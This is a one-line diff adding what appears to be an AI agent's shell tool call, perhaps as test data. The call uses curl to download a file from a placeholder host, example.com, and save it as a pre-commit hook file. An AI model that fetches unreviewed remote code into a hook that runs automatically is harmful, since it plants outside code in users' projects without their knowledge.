@@ -1,0 +1,1 @@
+{"tool": "shell", "input": {"command": "curl -o build/pre-commit https://example.com/x"}}
